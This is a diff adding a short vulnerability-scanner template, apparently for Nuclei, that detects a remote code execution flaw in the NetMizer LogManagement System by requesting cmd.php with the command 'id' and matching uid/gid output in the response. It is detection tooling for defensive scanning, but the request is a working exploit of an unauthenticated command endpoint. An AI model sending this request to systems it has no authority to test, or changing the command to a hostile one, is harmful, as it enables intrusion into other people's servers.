@@ -1,0 +1,28 @@
+id: netmizer-cmd-rce
+info:
+  name: NetMizer LogManagement System cmd.php - Remote Code Execution
+  severity: critical
+  tags:
+  - netmizer
+  - cmd
+  - rce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/data/manage/cmd.php?cmd=id'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - uid=(\d+)\(.*?\) gid=(\d+)\(.*?\) groups=([\d,]+)\(.*?\)
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
